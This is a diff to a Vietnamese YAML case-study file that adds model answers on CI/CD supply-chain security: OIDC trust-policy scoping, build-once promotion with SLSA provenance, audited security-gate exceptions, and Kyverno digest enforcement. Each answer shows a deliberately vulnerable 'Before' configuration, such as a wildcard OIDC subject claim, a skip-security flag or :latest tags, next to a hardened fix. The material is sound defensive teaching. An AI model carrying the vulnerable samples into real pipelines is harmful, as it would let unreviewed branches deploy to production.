+          OIDC thay thế AWS Access Key dài hạn bằng token ngắn hạn (`sts:AssumeRoleWithWebIdentity`), nhưng nếu IAM Trust Policy phía cloud dùng wildcard quá rộng (`repo:org/app:*`), **bất kỳ nhánh nào** (kể cả nhánh `feature/test-oidc` hoặc một PR chưa review) đều xin được OIDC JWT từ GitHub và giả danh lấy quyền triển khai lên môi trường production!
+
+          **Before (Vulnerable AWS IAM OIDC Trust Policy):**
+          ```json
+          {
+            "Version": "2012-10-17",
+            "Statement": [
+              {
+                "Effect": "Allow",
+                "Principal": { "Federated": "arn:aws:iam::<ACCOUNT_ID>:oidc-provider/token.actions.githubusercontent.com" },
+                "Action": "sts:AssumeRoleWithWebIdentity",
+                "Condition": {
+                  "StringLike": {
+                    "token.actions.githubusercontent.com:sub": "repo:org/payment-svc:*"
+                  }
+                }
+              }
+            ]
+          }
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Siết chặt OIDC Trust Policy phía Cloud theo đúng `environment:production` + `job_workflow_ref` (Terraform `oidc_prod_trust.tf`):**
+          ```json
+          // After (Fixed) — IAM Trust Policy chỉ chấp nhận token từ Environment "production" & đúng workflow cố định
+          {
+            "Version": "2012-10-17",
+            "Statement": [
+              {
+                "Effect": "Allow",
+                "Principal": { "Federated": "arn:aws:iam::<ACCOUNT_ID>:oidc-provider/token.actions.githubusercontent.com" },
+                "Action": "sts:AssumeRoleWithWebIdentity",
+                "Condition": {
+                  "StringEquals": {
+                    "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+                    "token.actions.githubusercontent.com:sub": "repo:org/payment-svc:environment:production",
+                    "token.actions.githubusercontent.com:job_workflow_ref": "org/payment-svc/.github/workflows/deploy-prod.yml@refs/heads/main"
+                  }
+                }
+              }
+            ]
+          }
+          ```
+
+          **B. Kết hợp Environment Protection Rules & `id-token: write` giới hạn ở đúng job Deploy trong Workflow:**
+          ```yaml
+          jobs:
+            deploy-prod:
+              runs-on: ubuntu-latest
+              environment: production # Bắt buộc manual approval + chỉ cho phép chạy từ nhánh main
+              permissions:
+                id-token: write
+                contents: read
+              steps:
+                - uses: aws-actions/configure-aws-credentials@e3dd6a429d7300a6a4c196c26e071d48e0be42e1 # v4.0.2 pinned SHA
+                  with:
+                    role-to-assume: arn:aws:iam::<ACCOUNT_ID>:role/payment-prod-deployer
+                    aws-region: ap-southeast-1
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra tĩnh Trust Policy và diễn tập nhánh `feature/*` thử lấy token production:**
+             ```bash
+             python3 -m json.tool oidc_prod_trust.json > /dev/null
+             # Chạy thử job từ nhánh feature/* gọi sts:AssumeRoleWithWebIdentity -> phải bị từ chối AccessDenied + chặn bởi Environment branch rule!
+             ```
+          2. **Case biên cần tự thử:** nếu repo bật `Custom OIDC subject claim` ở cấp GitHub Organization (`include_claim_keys: ["repository_owner_id", "repository_id", "environment", "ref"]`), bạn chống được luôn rủi ro **repo rename** (người khác chiếm lại tên repo cũ) bằng cách ràng buộc theo `repository_id` bất biến thay vì tên repo!
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Ứng dụng Java được kiểm thử thành công trên runner A, nhưng job publish ở runner B tự build lại JAR và tạo container image với cùng tag như bản đã duyệt. Báo cáo kiểm thử lưu commit Git, còn registry chỉ lưu tag; hai lần build cho ra checksum khác nhau và bản production không có bằng chứng liên kết với kết quả kiểm thử. Nhóm cần xác định thông tin nguồn gốc bản dựng, tính toàn vẹn và dấu vết chuyển giao artifact cần có để đánh giá tính đáng tin cậy của lần phát hành."
         resolve: "Sửa đổi pipeline theo nguyên tắc Build Once, Promote Many: biên dịch JAR và đóng gói container image duy nhất một lần, chạy kiểm thử trực tiếp trên chính artifact/digest đó rồi đẩy vào registry và tạo bằng chứng nguồn gốc (build provenance attestation theo chuẩn SLSA/Sigstore Cosign) gắn với SHA256 digest và commit Git. Job triển khai chỉ kéo đúng `image@sha256:...` đã được ký xác nhận và gắn với báo cáo kiểm thử đạt chuẩn thay vì biên dịch lại trên runner B."
         knowledge: "Biên dịch lại ở bước phát hành phá vỡ chuỗi bảo đảm toàn vẹn (chain of custody) vì mã nhị phân đưa ra production không phải là bản đã vượt qua kiểm thử. Bằng chứng nguồn gốc bản dựng (SLSA Provenance) liên kết bất biến giữa commit Git, định danh workflow/runner tạo bản dựng và SHA256 digest của artifact giúp xác minh nguồn gốc trước khi triển khai."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Khi runner A build + test xong rồi runner B lại chạy `mvn package` và `docker build` lại từ đầu, chuỗi tin cậy (*Chain of Custody*) bị đứt gãy hoàn toàn:
+          - Hai bản build khác checksum (do khác timestamp, cache, hoặc plugin) đồng nghĩa **bản chạy ở production chưa hề được test trên runner A**.
+          - Không có attestation gắn chặt `image@sha256:...` với commit Git, workflow tạo bản dựng và báo cáo kiểm thử.
+
+          **Before (Vulnerable pipeline build lại 2 lần theo tag khả biến):**
+          ```yaml
+          # NGUY HIỂM: Job A build+test, Job B build lại và push tag :v1.2.0
+          jobs:
+            test:
+              steps: [ run: "./mvnw test" ]
+            publish:
+              needs: test
+              steps: [ run: "./mvnw package && docker build -t nexus.example.com/app:v1.2.0 . && docker push ..." ]
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **Pipeline Build Once + Sinh SLSA Build Provenance Attestation + Ký Cosign & Promotion theo Digest:**
+          ```yaml
+          # After (Fixed) — .github/workflows/build-attest-deploy.yml
+          jobs:
+            build-and-sign:
+              runs-on: ubuntu-latest
+              permissions:
+                contents: read
+                id-token: write      # Để ký không cần khóa cứng (Sigstore OIDC) & sinh SLSA provenance
+                attestations: write
+                packages: write
+              outputs:
+                image_digest: ${{ steps.push.outputs.digest }}
+              steps:
+                - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11
+                - run: ./mvnw -B -C clean package -DskipTests
+                - name: Build & Push single immutable image by digest
+                  id: push
+                  run: |
+                    docker build -t nexus.example.com/payment:${{ github.sha }} .
+                    docker push nexus.example.com/payment:${{ github.sha }}
+                    DIGEST=$(docker inspect --format='{{index .RepoDigests 0}}' nexus.example.com/payment:${{ github.sha }} | cut -d'@' -f2)
+                    echo "digest=${DIGEST}" >> "$GITHUB_OUTPUT"
+                - name: Generate SLSA Build Provenance Attestation
+                  uses: actions/attest-build-provenance@1c608d11d69870c2092266b3f9a6f3abbf17002c # v1.4.3 pinned SHA
+                  with:
+                    subject-name: nexus.example.com/payment
+                    subject-digest: ${{ steps.push.outputs.digest }}
+                    push-to-registry: true
+
+            verify-and-deploy:
+              needs: build-and-sign
+              environment: production
+              steps:
+                # 1. Xác minh artifact thực sự được build từ đúng repo & workflow chính chủ trước khi chạy test/deploy
+                - name: Verify SLSA Provenance & Signature before deploy
+                  run: |
+                    gh attestation verify "oci://nexus.example.com/payment@${{ needs.build-and-sign.outputs.image_digest }}" \
+                      --owner org --signer-workflow "org/payment-svc/.github/workflows/build-attest-deploy.yml"
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra tĩnh chứng thực SLSA / Cosign ngay trước bước deploy vào Kubernetes:**
+             ```bash
+             cosign verify-attestation --type slsaprovenance \
+               --certificate-identity-regexp="https://github.com/org/payment-svc/.*" \
+               --certificate-oidc-issuer="https://token.actions.githubusercontent.com" \
+               nexus.example.com/payment@sha256:9f86d081884c...
+             ```
+          2. **Case biên cần tự thử:** triển khai thêm **Admission Controller (Kyverno `verifyImages`)** trên Kubernetes để ngay cả khi có người cố tình sửa Deployment trỏ sang một image tự build thủ công trên laptop, cụm Kubernetes vẫn từ chối tạo Pod vì thiếu attestation hợp lệ từ CI workflow!
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -71,13 +593,151 @@ caseStudy:
         situation: "Đội DevSecOps áp dụng security gate gồm SAST, SCA và quét container trước khi deploy. Một bản hotfix quan trọng báo lỗi SCA mức cao ở phụ thuộc bắc cầu, quét container chưa xong vì dịch vụ scanner gián đoạn, còn trưởng nhóm yêu cầu tạm bỏ qua toàn bộ gate để khôi phục hoạt động. Những lần miễn trừ trước không có người chịu trách nhiệm hay hạn xử lý. Nhóm cần đánh giá cách ưu tiên rủi ro, điều kiện quyết định phát hành và hồ sơ ngoại lệ có thể kiểm toán."
         resolve: "Không tắt toàn bộ security gate một cách mù quáng; phân tách đánh giá rủi ro theo từng lớp kiểm tra: với lỗ hổng SCA bắc cầu, kiểm tra nhanh xem hàm lỗi có thực sự được gọi hay nằm trong đường thực thi của ứng dụng (reachability/VEX) để quyết định chặn hay cho phép kèm bản vá tiếp theo; với scanner container bị gián đoạn, thử quét bằng công cụ dự phòng cục bộ trên runner trước khi cấp phép ngoại lệ tạm thời. Nếu bắt buộc phải phát hành hotfix để khôi phục sự cố, lập hồ sơ ngoại lệ bắt buộc có mã ticket, lý do kỹ thuật, người phê duyệt chịu trách nhiệm (Security/Engineering owner) và ngày hết hạn tự động (ví dụ 7 ngày) để chặn lần phát hành kế tiếp nếu chưa khắc phục."
         knowledge: "Security gate hiệu quả cần phân biệt giữa kiểm soát phòng ngừa cứng và quy trình ngoại lệ có kiểm toán (auditable exception/break-glass). Mọi lần bỏ qua cổng kiểm tra trong tình huống khẩn cấp đều phải giới hạn phạm vi một bản phát hành cụ thể, gắn trách nhiệm phê duyệt và thời hạn khắc phục rõ ràng thay vì vô hiệu hóa vĩnh viễn."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Khi gặp sự cố cần hotfix mà bỏ qua toàn bộ security gate (`SKIP_SECURITY_GATES=true`) hoặc xóa hẳn check khỏi workflow:
+          1. Không có tách bạch giữa lỗ hổng thực sự chạm đường thực thi (*reachable*) với lỗ hổng bắc cầu không gọi tới.
+          2. Ngoại lệ không gắn mã CVE cụ thể, không có người chịu trách nhiệm ký duyệt và **không có ngày hết hạn**, khiến trạng thái "miễn trừ tạm" biến thành lỗ hổng tồn tại vĩnh viễn trên production!
+
+          **Before (Vulnerable workflow flag tắt toàn bộ cổng bảo mật):**
+          ```yaml
+          # NGUY HIỂM: biến boolean cho phép tắt sạch SAST + SCA + Container Scan không dấu vết
+          - name: Security Gate
+            if: ${{ inputs.skip_security != true }}
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Quy trình đánh giá theo tầng + Chính sách OPA/Conftest kiểm soát ngoại lệ có hạn sử dụng (`security_exception_gate.rego` + `exceptions.yml`):**
+          ```yaml
+          # security/exceptions.yml (Lưu trong Git, yêu cầu CODEOWNERS @org/security-leads duyệt)
+          exceptions:
+            - id: EX-2026-114
+              cve: CVE-2026-44102
+              package: org.apache.commons:commons-compress
+              image_digest: "sha256:9f86d081884c..." # Chỉ áp dụng cho đúng 1 artifact/hotfix
+              justification: "Transitive dependency unused in payment hotfix (VEX not_affected)"
+              approver: "sec-lead@example.com"
+              incident_ticket: "INC-9021"
+              expires_at: "2026-12-07T23:59:59Z" # Tự động hết hạn sau 7 ngày!
+          ```
+          ```rego
+          # policy/security_exception_gate.rego (Chạy trong CI trước bước Deploy)
+          package pipeline.security_gate
+
+          import rego.v1
+
+          # Từ chối nếu có ngoại lệ đã quá hạn hoặc thiếu người phê duyệt / ticket sự cố
+          deny contains msg if {
+            some ex in input.exceptions
+            ex.approver == ""
+            msg := sprintf("Exception %s missing approver", [ex.id])
+          }
+
+          deny contains msg if {
+            some ex in input.exceptions
+            time.parse_rfc3339_ns(ex.expires_at) < time.now_ns()
+            msg := sprintf("Exception %s for %s EXPIRED at %s — block release!", [ex.id, ex.cve, ex.expires_at])
+          }
+          ```
+
+          **B. Fallback Scanner cục bộ khi dịch vụ scanner tập trung gián đoạn (tránh mù hoàn toàn khi hotfix):**
+          ```bash
+          # Chạy Trivy cục bộ trên runner kèm VEX/Exception file đã được kiểm soát bằng OPA
+          conftest test security/exceptions.yml -p policy/security_exception_gate.rego
+          trivy image --exit-code 1 --severity CRITICAL,HIGH --ignorefile .trivyignore.yaml \
+            "nexus.example.com/payment@${IMAGE_DIGEST}"
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm chứng chính sách OPA chặn ngoại lệ hết hạn hoặc thiếu approver:**
+             ```bash
+             conftest test security/exceptions.yml -p policy/security_exception_gate.rego
+             # Đặt thử expires_at về ngày hôm qua -> conftest phải fail exit code 1 và chặn hotfix/release tiếp theo!
+             ```
+          2. **Case biên cần tự thử:** thử khai báo một ngoại lệ dùng `cve: "*"` hoặc bỏ trống `image_digest` — viết thêm rule Rego từ chối mọi wildcard (`contains(ex.cve, "*")`) và bắt buộc khớp đúng `image_digest` hoặc `service_version` để một ngoại lệ hotfix không thể bị lợi dụng cho các bản phát hành khác.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Hai pipeline khác nhau có quyền deploy lên production của dịch vụ tài khoản; pipeline thứ nhất triển khai image sau phê duyệt thủ công, pipeline thứ hai tự động cập nhật lại deployment bằng tag `latest` khi có commit mới. Sau sự cố, dashboard chỉ ghi tên người bấm phê duyệt và thời gian chạy, nhưng không chứng minh được digest image nào đang hoạt động hoặc job nào đã thay đổi cấu hình. Nhóm cần thiết kế yêu cầu kiểm toán chuỗi triển khai, xác minh phiên bản chạy thực tế và điều tra thao tác ngoài quy trình."
         resolve: "Thu hồi quyền triển khai lên production của pipeline tự động dùng tag `latest`, chỉ giữ duy nhất một đường triển khai được ủy quyền (single authorized deployment path) dùng digest bất biến `image@sha256:...` gắn với môi trường cần phê duyệt. Mở rộng nhật ký kiểm toán triển khai (Kubernetes Audit Logs, Admission Controller logs và Deployment history) để lưu đủ bộ tứ thông tin: định danh pipeline/run ID, commit nguồn, SHA256 digest của image được áp dụng và danh tính người duyệt; đồng thời bật cơ chế đối soát cấu hình liên tục (GitOps drift detection / Admission verification) để phát hiện ngay mọi thay đổi ngoài quy trình."
         knowledge: "Kiểm toán chuỗi triển khai (deployment auditability) đòi hỏi khả năng truy ngược từ workload đang chạy ở runtime (`imageID`/digest thực tế trong cụm) về đúng pipeline run, nguồn mã và bản ghi phê duyệt. Khi tồn tại nhiều đường triển khai song song hoặc dùng tag khả biến `latest`, mọi dấu vết phê duyệt ở dashboard trở nên vô nghĩa vì cấu hình thực tế có thể bị ghi đè ngoài tầm kiểm soát."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Khi hai pipeline cùng có quyền `kubectl set image` / deploy lên cụm production — đặc biệt pipeline số 2 dùng tag khả biến `:latest` và ghi đè trực tiếp không qua phê duyệt — nhật ký phê duyệt ở dashboard trở nên vô giá trị: không thể truy vết digest thực tế nào đang chạy trong Pod và ai/job nào đã đổi nó.
+
+          **Before (Vulnerable Kubernetes RBAC & Deployment dùng tag `:latest`):**
+          ```yaml
+          # NGUY HIỂM: nhiều ServiceAccount deploy trực tiếp + image dùng tag khả biến :latest
+          containers:
+            - name: account-service
+              image: nexus.example.com/account-svc:latest
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Cưỡng chế tại Kubernetes Admission Controller (Kyverno `ClusterPolicy`) — chỉ nhận image ghim `@sha256:...` và chỉ cho phép duy nhất tài khoản Argo CD / GitOps được ủy quyền sửa Deployment Production:**
+          ```yaml
+          # After (Fixed) — kyverno-prod-deploy-guard.yaml
+          apiVersion: kyverno.io/v1
+          kind: ClusterPolicy
+          metadata:
+            name: require-immutable-digest-and-single-deployer
+          spec:
+            validationFailureAction: Enforce
+            rules:
+              - name: block-mutable-image-tags
+                match:
+                  any:
+                    - resources:
+                        kinds: [ Deployment, StatefulSet ]
+                        namespaces: [ production ]
+                validate:
+                  message: "Production images MUST pin @sha256: digest (mutable tags like :latest are forbidden)."
+                  foreach:
+                    - list: "request.object.spec.template.spec.containers"
+                      pattern:
+                        image: "*@sha256:*"
+              - name: require-deployment-audit-annotations
+                match:
+                  any:
+                    - resources:
+                        kinds: [ Deployment ]
+                        namespaces: [ production ]
+                validate:
+                  message: "Missing mandatory audit annotations (pipeline-run-id, git-commit, approver)."
+                  pattern:
+                    metadata:
+                      annotations:
+                        audit.org/pipeline-run-id: "?*"
+                        audit.org/git-commit: "?*"
+                        audit.org/approver: "?*"
+          ```
+
+          **B. Lệnh đối chiếu kiểm toán runtime thực tế đang chạy trong Kubernetes vs hồ sơ phát hành (`audit_prod_runtime.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          # 1. Lấy chính xác SHA-256 imageID đang chạy trong Pod + annotation truy vết pipeline
+          kubectl get pods -n production -l app=account-service \
+            -o jsonpath='{range .items[*]}{.metadata.name}{"\t"}{.status.containerStatuses[0].imageID}{"\n"}{end}'
+          kubectl get deploy account-service -n production \
+            -o jsonpath='{.metadata.annotations}'
+
+          # 2. Thu hồi ngay RoleBinding của pipeline phụ tự động để chỉ còn 1 đường triển khai duy nhất
+          kubectl delete rolebinding legacy-auto-deployer-rb -n production --dry-run=client -o yaml
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra tĩnh manifest Kyverno và mô phỏng từ chối Deployment dùng tag `:latest` hoặc thiếu annotation kiểm toán:**
+             ```bash
+             kubectl apply --dry-run=client -f kyverno-prod-deploy-guard.yaml
+             # Dùng Kyverno CLI test policy trên Deployment mẫu có :latest -> kết quả phải FAIL
+             ```
+          2. **Case biên cần tự thử:** kiểm tra **Kubernetes API Server Audit Logs** đối với mọi `UPDATE`/`PATCH` trên `deployments` ở namespace `production` có `user.username` khác `system:serviceaccount:argocd:argocd-application-controller` để phát hiện ngay mọi thao tác `kubectl edit` hoặc `kubectl set image` bằng tay ngoài quy trình GitOps!
         readmeRelated:
           anchorList: []
